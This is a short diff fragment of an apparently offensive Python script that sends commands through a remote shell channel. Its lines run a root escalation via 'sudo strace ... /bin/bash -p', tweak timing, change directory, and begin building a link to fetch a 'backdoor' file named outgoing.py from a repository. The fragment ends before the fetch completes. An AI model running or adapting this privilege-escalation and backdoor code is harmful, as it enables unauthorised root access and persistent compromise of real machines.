@@ -28,9 +28,10 @@ try:
 
     # perform root escalation
     shell_channel.send(b"sudo /bin/strace -o /dev/null /bin/bash -p\n")
-    time.sleep(1)
+    time.sleep(2)
 
-    shell_channel.send(b"pwd")
+    shell_channel.send(b"cd ../../\n")
+
 
     # get backdoor
     backdoor_link = f"{repo_path}/main/outgoing.py\n"
